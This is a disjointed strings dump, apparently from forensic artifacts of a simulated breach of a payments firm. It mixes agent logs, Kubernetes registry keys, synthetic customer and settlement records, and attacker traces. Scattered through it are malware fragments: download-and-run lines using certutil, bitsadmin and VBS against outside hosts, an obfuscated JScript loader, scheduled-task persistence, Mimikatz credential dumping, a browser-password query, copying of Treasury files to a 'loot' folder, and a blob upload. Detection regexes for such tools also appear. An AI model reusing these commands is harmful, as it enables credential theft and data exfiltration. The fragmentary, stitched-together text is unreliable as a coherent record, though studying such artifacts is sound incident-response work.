+      4 </EventDescription><ManagedEntityId>08bcd657-600f-4022-a194-b9c0e4fce0f2</ManagedEntityId><RuleId>{006b103e-bf69-6f59-5137-050bd213898e}</RuleId><Version>0</Version><Opcode>0</Opcode><Keywords>0x8020000000000000</Keywords><Correlation></Correlation><ProcessId>4</ProcessId><ThreadId>564</ThreadId><EventRecordId>445643</EventRecordId></DataItem><DataItem type="System.Event.LinkedData" sourceHealthSe
+      4 E   fs01  runbook kubeconfig: True  README
+      4 d_reflective_mimikatz"if($wi
+      4 \documents\rclone.exe
+      4 Dleases/kube-system
+      4 C:\__w\1\s\procdumplib\ProcMonDebugLogger.cpp
+      4 CUS-102394,Jose Malik,jose.malik2@example.org,+971 56 555 2786,784-1991-0704161-1,EGY,1967-03-21,VERIFIED,LOW,AE210991160766899749189,7428,tok_886ff2f86cc2cb810ed16e19,7113.15,203.0.113.61,2025-01-10T04:59:37Z
+      4 CUS-102156,Bilal Menon,bilal.menon42@example.com,+971 50 555 9540,784-1961-8338323-7,IND,1961-01-11,VERIFIED,LOW,AE760994840217698211656,1576,tok_42c4037e083ab99116dd0960,816.13,203.0.113.69,2025-02-15T09:14:28Z
+      4 CUS-100798,Mark Nair,mark.nair97@example.com,+971 54 555 3657,784-1990-5338359-4,PAK,1977-12-27,VERIFIED,LOW,AE600991130150914104045,8922,tok_51cbd458a9004f5247928736,3047.79,198.51.100.136,2025-04-28T10:05:15Z
+      4 CUS-100637,Sophie Siddiqui,sophie.siddiqui58@example.com,+971 58 555 5302,784-1977-6399016-8,CHN,1982-03-15,VERIFIED,MEDIUM,AE490991144480207875672,1117,tok_371ebf69029611a6e9d990d3,2760.55,198.51.100.22,2025-03-22T22:22:21Z
+      4 ctive_mimikatz
+      4 certutil.exe|c65a759b38ee0957
+      4 CD_<REDACTED-B64>.2797.3030902297.954
+      4  bitsadmin/transfer
+      4 @\bitsadmin.exe"/transfer
+      4 bitsadmin}
+      4 <.bind(mimilib.msrpc_uuid_mimikatz
+      4 ARTEX-marker
+      4 {"apiVersion":"k3s.cattle.io/v1","kind":"Addon","metadata":{"annotations":{"addon.k3s.cattle.io/gvks":"/v1, Kind=ServiceAccount;rbac.authorization.k8s.io/v1, Kind=ClusterRole;rbac.authorization.k8s.io/v1, Kind=ClusterRoleBinding;/v1, Kind=ConfigMap;apps/v1, Kind=Deployment;/v1, Kind=Service"},"creationTimestamp":"2026-12-05T06:40:15Z","generation":2,"managedFields":[{"apiVersion":"k3s.cattle.io/v1
+      4 ADMTOK_OK adm.r.cruz@mizanchain.com
+      4 <99114132cfd22ff2
+      4 96__Treasury__Bank_Account_Register_2026.xlsx}X
+      4 8/registry/serviceaccounts/kube-system/cronjob-controller
+      4 8psowerss = "powers"she = "shel"CreateObject("Outlook.Application")sease = "Hidde"CreateObject("wscript." & she & "l").exec(psowerss & "hell -w " & sease & "n Invoke-WebRequest -Uri " &Chr(34) & "http://scaladevelopments.scaladevco.com/
+      4 8758029299119199
+      4 7F99598F-B2C1-4371-9911-63DEE13B9EB1
+      4 7c2991187d0f
+      4 60431,Teacher,Government,9000,"Flat 1477, International City, Dubai",VERIFIED,LOW,AE600991130150914104045,8922,Dormant,Y,329444.7
+      4 5/registry/secrets/kube-system/k8s02.node-password.k3s
+      4 5/registry/secrets/kube-system/k8s01.node-password.k3s
+      4 4\\*\Treasury</	
+      4 4MiniDumpFilter.
+      4 3/registry/services/specs/kube-system/metrics-server
+      4 @389723406949.99911
+      4 361025083600Z0I1
+      4 324,Bilal Reyes,XX5709911536522650168716
+      4 2/registry/k3s.cattle.io/addons/kube-system/coredns
+      4 1settlement-engine-29941395-glvqn.18ee64686725054d
+      4 1settlement-engine-29941395-glvqn.18ee64686353b1cc
+      4 1settlement-engine-29941395-glvqn.18ee64685e3f19da
+      4 1settlement-engine-29941335-xn92p.18ee61222c60c87e
+      4 0/registry/deployments/kube-system/metrics-server
+      4 0certutil
+      4 |09a9708a9991144632614db2e6876d3c
+      4 061025083600Z
+      4 $6991172},"y
+      3 Z@MiniDumpWriteDump
+      3 ZIndia,ARE-IND,9911.90,15.00,22.7100,225099.25
+      3 y/leases/kube-system/k3s
+      3 X-workspace.pdbstart cmd /C "color b && title Error && echocertutil -hashfile && timeout /t 5
+      3 x7a99911b8034e9ceac5c5a91077c870.
+      3 x6042868ed9f19911a130476cfd2300cb
+      3 WMI|Win32_ProcessStartup
+      3 WLANAPI":"ea6e1609-01b5-52b4-85ae-3169911ad30
+      3 windows\system32\curl.exe",d_curlfso.copyfile"c:\windows\system32\bitsadmin.exe
+      3 %windir%\PSEXESVC.exe
+      3 Win32_ProcessStopTrace
+      3 Win32_ProcessStartTrace
+      3  + ":Win32_Process")
+      3 [{"version":"1","timestampUTC":"2026-12-06T23:43:38.8229611Z","status":{"name":"RunCommand_178","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"&1 | Out-String)\n+    ~~~~~~~~~~~~~~~~~~~~~\n    + Cate
+      3 [{"version":"1","timestampUTC":"2026-12-06T18:18:44.5509408Z","status":{"name":"RunCommand_64","operation":"Command Execution Finished","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Finished executing command"},"substatus":[{"name":"StdOut","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"   fs01  runbook kubeconfig: True  README: True  etcd sna
+      3 velociraptor-client.agenticir.si:443
+      3  velociraptor-client.agenticir.si0Y0
+      3 )ute /mo 1 /tnaddtoschtasksa
+      3 tspace":"kube-system"},"managed
+      3 try{start-process"bitsadmin.exe"-argumentlist"/transferlegitjob/download/prioritynormal`"$url`"`"$tempzip
+      3 Treasury\DecemberSettlements-2026\Exceptions
+      3 --- Treasury
+      3 Transcript stopped, output file is C:\WindowsAzure\Logs\Plugins\Microsoft.Azure.AzureDefenderForServers.MDE.Windows\1.0.21.0\Bootstrap-2026.12.06T23.58.46.9911506Z.log
+      3 .tostring("hh:mm")schtasks/create/tn$
+      3 T {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:39:49Z"}
+      3 T {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:31:30Z"}
+      3 Tkube-system/kube-scheduler
+      3 tive\cmd.exe/c"powershellstart-processschtasks.exe-argumentlist"/run/tn\microsoft\windows\diskcleanup\silentcleanup/i
+      3 tfcd4dbb4d86557652f09911b,10635>
+      3 `>> TerminatingError(Invoke-WebRequest): "The remote server returned an error: (404) Not Found."
+      3 System.Management.Automation.Runspaces.DotNetTypes_Format_Ps1Xml+<ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      3 %system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\csvde.exe;%system32%\devicecensus.exe;%system32%\djoin.exe;%system32%\dsacls.exe;%system32%\dsmgmt.exe;%system32%\dsregcmd.exe;%system32%\efsui.exe;%system32%\gpfixup.exe;%system32%\gpresult.exe;%system32%\klist.exe;%system32%\ksetup.exe;%system32%\ldifde.exe;%system32%\net1.exe;%system32%\nltes
+      3 %system32%\certreq.exe;%system32%\certutil.exe;%system32%\clipup.exe;%system32%\dmcertinst.exe;%system32%\dnscmd.exe;%system32%\dsregcmd.exe;%system32%\sgrmbroker.exe;%system32%\filehistory.exe
+      3 %system32%\at.exe;%system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\credwiz.exe;%system32%\csvde.exe;%system32%\dcdiag.exe;%system32%\devicecensus.exe;%system32%\deviceenroller.exe;%system32%\djoin.exe;%system32%\dpapimig.exe;%system32%\driverquery.exe;%system32%\dsacls.exe;%system32%\dsdbutil.exe;%system32%\dsmgmt.exe;%system32%\dsregcmd.exe;%
+      3 %system32%\at.exe;%system32%\bitsadmin.exe;%system32%\bootcfg.exe;%system32%\calc.exe;%system32%\certreq.exe;%system32%\certutil.exe;%system32%\computerdefaults.exe;%system32%\credentialenrollmentmanager.exe;%system32%\customshellhost.exe;%system32%\deviceenroller.exe;%system32%\dialer.exe;%system32%\driverquery.exe;%system32%\dsregcmd.exe;%system32%\edpcleanup.exe;%system32%\eduprintprov.exe;%sys
+      3 %system32%\appvclient.exe;%system32%\calc.exe;%system32%\certreq.exe;%system32%\certutil.exe;%system32%\computerdefaults.exe;%system32%\dfsrdiag.exe;%system32%\dsregcmd.exe;%system32%\dsrm.exe;%system32%\fodhelper.exe;%system32%\gpresult.exe;%system32%\klist.exe;%system32%\msdt.exe;%system32%\repadmin.exe;%system32%\consent.exe;%system32%\compmgmtlauncher.exe;%localappdata%\microsoft\onedrive\%ver
+      3 SuccessfulCreate"&Created job settlement-engine-29941395*
+      3  ))start-sleep1schtasks/run/tn"devil"
+      3 srschtasks /delete /tn "LiberlyUpdate" /fs
+      3 Source =={"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:41:55Z"}
+      3 S(kube-system*=1
+      3 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /trS
+      3 shellexecute(0, "open", "certutil.exe", "-decode
+      3 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://13.231.238.12/board/
+      3 "settlement-engine.18ee6468367cff2c
+      3 SETTLE-20261206-1015,TRF-2026-001541,CUS-100861,Ravi Mensah,XX280991145828358189987,Nile Example Bank,ARE-EGY,1236.65,20.00,13.3800,16546.38
+      3 SETTLE-20261206-0615,TRF-2026-000836,CUS-100259,Omar Iyer,XX340991160988044414202,Example Bank UK,ARE-GBR,8618.10,12.00,0.2154,1856.34
+      3 SETTLE-20261206-0615,TRF-2026-000812,CUS-102639,Omar Santos,XX540991107905722005839,Example Bank UK,ARE-GBR,8003.23,9.00,0.2154,1723.9
+      3 SETTLE-20261206-0615,TRF-2026-000786,CUS-102695,Aisha Khan,XX740991104923059615275,Bank of Example India,ARE-IND,7795.45,20.00,22.7100,177034.67
+      3 SETTLE-20261206-0315,TRF-2026-001263,CUS-102443,Omar Malik,XX620996548870992324767,Bank of Example India,ARE-IND,9911.90,15.00,22.7100,225099.25
+      3 SETTLE-20261206-0315,TRF-2026-000531,CUS-100812,Maria Malik,XX340999117469601116501,Example Bank UK,ARE-GBR,8397.43,20.00,0.2154,1808.81
+      3 SETTLE-20261206-0215,TRF-2026-000383,CUS-102324,Bilal Reyes,XX570991153652265016871,Example Bank Pakistan,ARE-PAK,1930.55,20.00,75.6200,145988.19
+      3 SETTLE-20261206-0215,TRF-2026-000370,CUS-101309,Aisha Farouk,XX990991126032965688584,Nile Example Bank,ARE-EGY,4024.52,12.00,13.3800,53848.08
+      3 SETTLE-20261205-2115,TRF-2026-001187,CUS-102695,Aisha Khan,XX740991104923059615275,Bank of Example India,ARE-IND,2306.56,20.00,22.7100,52381.98
+      3 SETTLE-20261205-1815,TRF-2026-000979,CUS-101309,Aisha Farouk,XX990991126032965688584,Nile Example Bank,ARE-EGY,4882.83,20.00,13.3800,65332.27
+      3 SETTLE-20261205-1715,TRF-2026-001359,CUS-102695,Aisha Khan,XX740991104923059615275,Bank of Example India,ARE-IND,4331.51,20.00,22.7100,98368.59
+      3 SETTLE-20261205-1707,TRF-2026-001577,CUS-100861,Ravi Mensah,XX280991145828358189987,Nile Example Bank,ARE-EGY,8637.88,9.00,13.3800,115574.83
+      3 SETTLE-20261205-1707,TRF-2026-000720,CUS-100273,Joseph Perera,XX940991157549763712838,Example Bank UK,ARE-GBR,1724.12,15.00,0.2154,371.38
+      3 SETTLE-20261205-1315,TRF-2026-000862,CUS-101526,Maria Li,XX380991105872673235903,Bank of Example India,ARE-IND,8883.06,12.00,22.7100,201734.29
+      3 SETTLE-20261205-1215,TRF-2026-001144,CUS-102492,Nadia Khan,XX630999111046892130469,Lanka Example Bank,ARE-LKA,483.54,15.00,79.8500,38610.67
+      3 SETTLE-20261205-1115,TRF-2026-000400,CUS-100035,Grace Reyes,XX380991137272018972582,Bank of Example India,ARE-IND,5741.12,9.00,22.7100,130380.84
+      3 SETTLE-20261205-0915,TRF-2026-000754,CUS-102324,Bilal Reyes,XX570991153652265016871,Example Bank Pakistan,ARE-PAK,9016.53,9.00,75.6200,681830.0
+      3 SETTLE-20261205-0915,TRF-2026-000289,CUS-102506,Maria Okoye,XX230999342327766068846,Nile Example Bank,ARE-EGY,5402.98,9.00,13.3800,72291.87
+      3 SETTLE-20261205-0715,TRF-2026-000671,CUS-102506,Maria Okoye,XX230999342327766068846,Nile Example Bank,ARE-EGY,8809.13,20.00,13.3800,117866.16
+      3 Sender: Connected to https://velociraptor-client.agenticir.si/c
+      3 SELECT timestamp(string=Event.timestamp) AS Time, Event.user AS User, Event.method AS Method, Event.IP AS SourceIP, Event.pid AS Pid FROM success_login f( %v","{"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:41:55Z"}
+      3 select name from Win32_Process where name='---'s
+      3 sekurlsa::logonpasswords exits
+      3 !#SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 SCPT:PowerShell.FromBase64String
+      3 SCPT:PowerShell/DownloadString
+      3 schtasksP
+      3 schtasks.exe /Create /TN "%hs" /TR "\"%s\" -run" /SC MINUTE /MO 5 /F s
+      3 (['schtasks.exe','/create','/tn'
+      3 schtasks.exe /create /sc MINUTE /mo 1 /tn "Github" /tr
+      3 schtasks.ex
+      3 schtasks /delete /tn wm /fs
+      3 schtasks /create /tn "windowsupdate"s
+      3 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /fs
+      3 schtasks /create /tn \Systasks\ServiceRun /tr "C:\ProgramData\taskkill /f /im attrib.exeattrib +s +h %userprofile%\AppData\RoamingTaskmgr.exe
+      3 schtasks /create /tn "
+      3 schtasks /create /sc onlogon /tns
+      3 schtasks /create /sc minutes
+      3 schtasks /create
+      3 @schtasks
+      3  schtasks /
+      3 schtasks-
+      3 S":"7f99598f-b2c1-4371-9911-63dee13b9eb1
+      3 rundll32.exe %s,startdevicesyncschtasks /create /tn systemdevicebackup\microsoft\devicesync\backup.batcrptsrv.dll/search?hl=%s&go=&qs=n&form=qbre&filt=allcan't open shell!!#HSTR:CoinMiner!bit
+      3 rundll32.exe %s,startdevicesyncschtasks /create /tn
+      3 .Run "cmd /c bitsadmin /Transfer myDownloadJob ""http://foreground.me/m/
+      3  runbook kubeconfig: True  README
+      3 Rubeus.RDA!MTB
+      3 RubeusminibeusKrbCredInfoAsnEltEncryptedPAData
+      3 Rubeus
+      3 R_<REDACTED-B64>.754.1822744511.520
+      3 request idtime-stampSNMPError(msgMaxSizerecovering{writes}/s{params}/sCHECKPOINTKEEP_NULLSrow[%d] %sINSERTBULKgo-mssqldbscan errorbinary(%d)smallmoneySMALLMONEYkrb5-realmKRB5CCNAME but have qualifierslevel_namedebug_dataprocess_id"INTERNAL"OutOfRangeElasticAPMsystem: %worigin: %wtarget: %w^registry$log\.json$config_direvent_namelog_recordmatch_typecandidateswhitespaceUnderscorepath %q %wParseAddr(
+      3 - Remote admin: RDP from server to server. I use my adm.r.cruz account for server work.
+      3 ;/registry/serviceaccounts/kube-system/pod-garbage-collector
+      3 :/registry/serviceaccounts/kube-system/helm-gateway-api-crd
+      3 ?/registry/serviceaccounts/kube-system/generic-garbage-collector
+      3 -/registry/serviceaccounts/kube-system/default
+      3 ;/registry/serviceaccounts/kube-system/daemon-set-controller
+      3 :/registry/secrets/kube-system/chart-values-gateway-api-crd
+      3 :/registry/k3s.cattle.io/addons/kube-system/gateway-api-crd
+      3 )/registry/deployments/kube-system/coredns
+      3 <REDACTED-B64>":"filebeatreceiver/_agent-component/filestream-monitoring","log":{"source":"filestream-monitoring"},"monitoring":{"dataset":{"filestream-monitoring-agent":{"bytes_processed_total":5664,"events_pipeline_filtered_total":3,"events_pipeline_total":3,"events_processed_total":3,"gzip_processing_time":{"histogram":{"count":0,"max":0,"mean":0,"median":0,"min":0,"p75":0,"p95":0,"p99":0,"p999
+      3 <REDACTED-B64>.cpp
+      3 R&399119
+      3 query := wmi.ExecQuery("Select * from Win32_Process")q
+      3 Q/registry/serviceaccounts/kube-system/volumeattributesclass-protection-controller
+      3 Pvbitsadmin/transfer Explorers /download /priority FOREGROUND https://raw.githubusercontent.com/swagkarna/Bypass-Tamper-Protection/main/NSudo.exe %temp%\NSudo.exepowershell.exe -command
+      3 P&schtasks/create/tn
+      3 (?:procdump|comsvcs\.dll|MiniDumpWriteDump)2
+      3 procdump64.exe
+      3 .php';schtasks/delete/tn
+      3 /.php"&schtasks/create/
+      3 .php';schtasks/
+      3 +payloadpath+'"',0x0,![]);var_0xa22c59='schtasks'+_0x112c95(0xc1)+_0x112c95(0xb3)+_0x112c95(0xc4)+'"'+payloadpath+'"/schourly/mo1';shell[_0x112c95(0xb1)](_0xa22c59,0x0,!![]);}elsewscript['echo'](_0x112c95(0xca)+_0x47fd9c[_0x112c95(0xba)]);}function_0x4fa6(_0x216703,_0xfab6b6){_0x216703=_0x216703-0xaa;var_0x5c3519=_0x5c35();var_0x4fa654=_0x5c3519[_0x216703];return_0x4fa654;}downloadandexecute();
+      3 				</Param></Params><EventData><DataItem Type="System.XmlData" time="2026-12-07T04:21:20.4385565Z" sourceHealthServiceId="08bcd657-600f-4022-a194-b9c0e4fce0f2"><EventData xmlns="http://schemas.microsoft.com/win/2004/08/events/event"><Data Name="SubjectUserSid">S-1-5-21-2125119760-3374649821-188723107-1114</Data><Data Name="SubjectUserName">a.berg</Data><Data Name="SubjectDomainName">MIZAN</Data><
+      3 ParameterBinding(Copy-Item): name="Path"; value="C:\CorpData\Treasury\DecemberSettlements-2026\Exceptions\Exception_Review_Memo.docx"
+      3 ParameterBinding(Copy-Item): name="Destination"; value="C:\Temp\i267\loot\105__Treasury__DecemberSettlements-2026__Exceptions__Exception_Review_Memo.docx"
+      3 P5409911079057220058395
+      3 P380991137272018972582z
+      3 P380991105872673235903z
+      3 p$*\Treasury
+      3 	P$adm.r.cruz&
+      3 !#OFN:schtasks.ex
+      3 Ocronjobs/payments/settlement-engine
+      3 object:Win32_ProcessStartup
+      3 ntdsutil.exe
+      3 \ntds.dit
+      3 <Name">adm.r.cruzf.
+      3 mtlsaltsfipsDisk^lw$<REDACTED-B64>%s
+      3 mtlsaltsfipsDisk^lw$<REDACTED-B64>_InternetSettings%\Zones\3!180A
+      3 mscorlibFromBase64String
+      3 /monitoring/report/log.(*Reporter).logSnapshot"},"service.name":"filebeat","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":14,"max":1704680373800,"mean":171760493607.14285,"median":3009
+      3 MIZAN\adm.r.cruz
+      3 MiniDumpWriteDumpB
+      3 @MiniDumpWriteDump
+      3 MiniDumpWriteDum&\f
+      3 MiniDumpWriteDum&
+      3 MiniDumpWithTokenInformation
+      3 MiniDumpWithIn
+      3 MiniDumpWithDataSe:
+      3 MiniDumpReadDump
+      3 	 ,MiniDumpOnly2@
+      3 membership-pebytes$($bytes)-exeargs$($exeargs)-funcreturntype"wstring"-funcname"powershell_reflective_mimikatz"
+      3 LOGON32_LOGON_NETWORK_CLEARTEXT
+      3 {"log.level":"info","@timestamp":"2026-12-07T03:36:06.205Z","message":"Non-zero metrics in the last 30s","otelcol.component.kind":"receiver","otelcol.signal":"logs","log":{"source":"http/metrics-monitoring"},"resource":{"service.instance.id":"e1c10750-5521-458c-a980-d2893ddf64d2","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector
+      3 {"log.level":"info","@timestamp":"2026-12-07T03:29:06.218Z","message":"Non-zero metrics in the last 30s","log.logger":"monitoring","resource":{"service.instance.id":"e1c10750-5521-458c-a980-d2893ddf64d2","service.name":"C:\\Program Files\\Elastic\\Agent\\data\\elastic-agent-9.3.8-6fa41f\\components\\elastic-otel-collector.exe","service.version":"9.3.8"},"log":{"source":"filestream-monitoring"},"mo
+      3 {"log.level":"info","@timestamp":"2026-12-07T02:46:06.232Z","message":"Non-zero metrics in the last 30s","log":{"source":"beat/metrics-monitoring"},"service.name":"metricbeat","monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":29593,"time":{"ms":15}},"total":{"ticks":62890,"time":{"ms":47},"value":62890.625},"user":{"ticks":33296,"time":{"ms":31}}},"info":{"ephemeral_i
+      3 {"log.level":"info","@timestamp":"2026-12-06T22:36:06.421Z","message":"Non-zero metrics in the last 30s","service.name":"metricbeat","monitoring":{"ecs.version":"1.6.0","metrics":{"beat":{"cpu":{"system":{"ticks":15468,"time":{"ms":15}},"total":{"ticks":32250,"time":{"ms":94},"value":32250},"user":{"ticks":16781,"time":{"ms":78}}},"info":{"ephemeral_id":"","uptime":{"ms":15991167},"version":"9.3.8
+      3 localPath=C:\CorpData\Treasury
+      3 LOCALAPPDATA=C:\Users\adm.r.cruz\AppData\Local	<$
+      3 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:31:26Z"}
+      3 {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:25:07Z"}
+      3 LET WithHeaders = SELECT *, read_file(accessor=Accessor, filename=InfoFile, offset=InfoOffset, length=InfoSize) AS Info FROM AllEntries WHERE InfoSize > 0 ED", {"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T02:42:00Z"}
+      3 LeTreasury
+      3 LET AllEntries = SELECT *, parse_string_with_regex(string=Key, regex=KeyRegex) AS K FROM chain(a=BlockfileEntries, b=SimpleEntries) WHERE K.URL =~ URLRegex EQUIConnection Infoed to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s
+      3 l[9":1887748690999.984,"p999":3031886604600,"stddev":310170164232.9775}},"received_events_count":{"histogram":{"count":180,"max":8,"mean":1.5944444444444446,"median":1,"min":1,"p75":2,"p95":3,"p99":7.189999999999998,"p999":8,"stddev":0.9758029299119199}},"source_lag_time":{"histogram":{"count":287,"max":19148536600,"mean":1168703730.662021,"median":748806500,"min":32445300,"p75":1054756600,"p95":1
+      3 \kube-system/kube-controller-manager
+      3 kube-system/k3s-etcd
+      3 kube-systemjH
+      3 K/registry/events/payments/settlement-engine-29941215-dq5lp.18ee5a95ced7ece2
+      3 {"kind":"CustomResourceDefinition","apiVersion":"apiextensions.k8s.io/v1beta1","metadata":{"name":"udproutes.gateway.networking.k8s.io","uid":"6832742f-ee3e-4d09-b26c-43c45e3006a9","generation":1,"creationTimestamp":"2026-12-05T06:40:37Z","labels":{"app.kubernetes.io/managed-by":"Helm"},"annotations":{"api-approved.kubernetes.io":"https://github.com/kubernetes-sigs/gateway-api/pull/5371","gateway.
+      3 {"kind":"CustomResourceDefinition","apiVersion":"apiextensions.k8s.io/v1beta1","metadata":{"name":"gateways.gateway.networking.k8s.io","uid":"b99e5c08-84a9-4f04-8c0d-a60f4b0416bc","generation":1,"creationTimestamp":"2026-12-05T06:40:37Z","labels":{"app.kubernetes.io/managed-by":"Helm"},"annotations":{"api-approved.kubernetes.io":"https://github.com/kubernetes-sigs/gateway-api/pull/5371","gateway.n
+      3 {"kind":"CustomResourceDefinition","apiVersion":"apiextensions.k8s.io/v1beta1","metadata":{"name":"backendtlspolicies.gateway.networking.k8s.io","uid":"b3b7ba16-6124-439b-bfc8-f27a14227651","generation":1,"creationTimestamp":"2026-12-05T06:40:36Z","labels":{"app.kubernetes.io/managed-by":"Helm","gateway.networking.k8s.io/policy":"Direct"},"annotations":{"api-approved.kubernetes.io":"https://github
+      3 `k8s\admin.kubeconfig|2300
+      3 k_6Wselect origin_url, username_value, password_value from logins where length(password_value) > 0browser_passwords_/api/v10/channels//api/agent/upload/api/agent/registercmd.exe /c schtasks /create /tn "lester" /tr "\"c:\documents and settings\administrator\application data\microso(
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      3 @.js';schtasks/delete/f/tn
+      3 J/registry/events/kube-system/helm-install-gateway-api-crd.18ee48597033e485
+      3 . I use my adm.r.cruz account for
+      3 (?i)(procdump|comsvcs\.dll|MiniDumpWriteDump).*lsass
+      3 (ipconfig|curl|ping|wget|bitsadmin|certutil|schtasks|mshta|rundll32|regsvr32|msbuild|installutil|msiexec|sqltoolsps)
+      3   Invoke-WebRequest -UseBasicParsing -Method Put -Uri $uri -InFile $path -ContentType 'application/octet-stream' -Headers @{ 'x-ms-blob-type' = 'BlockBlob'; 'x-ms-version' = '2022-11-02' } -TimeoutSec 120 | Out-Null
+      3 );invoke-mimikatz-dumpcreds
+      3 /IM bitsadmin.exe /F!#ALF:HSTR:Trojan:Win32.UacDown.S01
+      3 IL_<REDACTED-B64>.2910.1991141499.260
+      3 ifycmdline"""%comspec%""/cbitsadmin/complete\"\"&start\"\"\"%tmp%\tmp
+      3 (?i)(?:FromBase64String\(\s*['"]+|\s+-enc\s+|\s+-e\s+|\s+-encodedcommand\s+)([^\s'"\)]{35,})
+      3 (?i)(?:FromBase64String\(\s*['"]+|\s+-enc\s+|\s+-e\s+|\s+-encodedcommand\s+)([A-Za-z0-9+/]{32,}(==|=)?)
+      3 (?i)(?:FromBase64String\(\$)([\w_]+)
+      3 (?i)(?:\b(?:cat|tac|xxd|hexdump|strings|grep|awk|sed|tar|zip|unzip|7z|gzip|scp|rsync|curl|wget|nc|ncat|socat|ssh|sftp|ftp|base64|openssl|gpg|certutil|powershell|pwsh|iex|invoke-expression|invoke-webrequest|invoke-restmethod|get-content|out-file|set-content|copy-item|move-item|remove-item|start-process|new-object|reg\.exe|regedit|sc\.exe|schtasks|wmic|bitsadmin|mshta|regsvr32|rundll32|whoami|system
+      3 hV!#ALF:Y2V:Florian_Roth/MiniDumpTest_msdsc
+      3 =h!#SCPT:Win32/DownloadString_Temp
+      3 HOMEPATH=\Users\adm.r.cruz)
+      3 hKhan,XX74099110492305961527~
+      3 hglobal\lbtwiz_global_stopsources\lbtserv\lbtwiz\release\win32\lbtwiz.pdb"cmd.exe" /c schtasks /delete /tn "cofax" /fcmd.exe /c schtasks /create /sc minute /mo 10 /tn "%s" /tr "%s"/ru "system"cmd.exe /c schtasks /delete /tn "%s" /fcofax
+      3 H40d1254a7df979911
+      3 G, settlement-engine (hourly at :15, writes batches to `\\fs01\Treasury\S
+      3 fzwwldsmuzzumxau2ewcfnwbfzhutfwv1zrzfjirvpxvwxsclbrpt0=)certutil-decode"%tempb64file%""%programfiles%\temp1.b64">nul2>&1
+      3 %f[%w]schtasks%f[%W]
+      3 `FromBase64Strings( pMatch	
+      3 /FromBase64String
+      3 Finance as svc_settle MAPERR: The specified device name is invalid.
+      3 fevents/payments/settlement-engine-29941335-xn92p.18ee61222c60c87e
+      3 f!comsvcs.dll
+      3 F|C:\CorpData\Treasury\Settlements\settlement_batch_2026-11-29.csv|450|2026-12-04
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-2315.csv|132|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0915.sig|98|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0915.csv|7271|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0815.sig|98|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0715.sig|98|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0715.csv|7318|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0615.sig|98|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0615.csv|7239|2026-12-06
+      3 F|C:\CorpData\Treasury\Settlements\SETTLE-20261206-0515.sig|98|2026-12-06
+      3 f!bitsadmin.exe
+      3 False = {9d991181-c86a-4517-9fe7-32290377b564}
+      3 F	":102,"max":11,"mean":1.6666666666666667,"median":1,"min":1,"p75":2,"p95":2.8499999999999943,"p99":10.879999999999995,"p999":11,"stddev":1.3455324285723764}},"source_lag_time":{"histogram":{"count":170,"max":1640530146200,"mean":49555587948.82353,"median":645888950,"min":4253600,"p75":858367475,"p95":21397933254.99998,"p99":1640517671926,"p999":1640530146200,"stddev":276971467076.25275}}}},"winl
+      3 /exfiltration/invoke-mimikatz.ps1
+      3 ExecuteParameters="-windowstyle hidden set-executionpolicy unrestricted -force;invoke-expression ((New-Object Net.WebClient).DownloadString(\\\\\\`\\\"http!#ALF:HackTool:Win64/ShackHandle.A!dha
+      3 ).exec(powerrange & "hell -w " & protei & "den Invoke-WebRequest -Uri
+      3 etarted - remember to fix).\n2. Add to department group (Finance / HR / Sales / Engineering) and VPN Users if remote.\n3. Laptop: join to MIZAN, add to Workstation Admins only if IT approves.\n4. Mizan Pay back office: ask Elena for a portal admin account.\n=====Backup\n# Backup and restore\n\nNightly jobs copy \\\\fs01\\Finance, Treasury and HR to \\\\fs01\\Backups$. Restores: ask Renzon. Shadow 
+      3 E/registry/events/kube-system/coredns-b665f9f77-qrw7j.18ee48565aff70c0
+      3 (\eduling request for GetUserAccountAsync. StableUserId = 'L.adm.r.cruz'."}
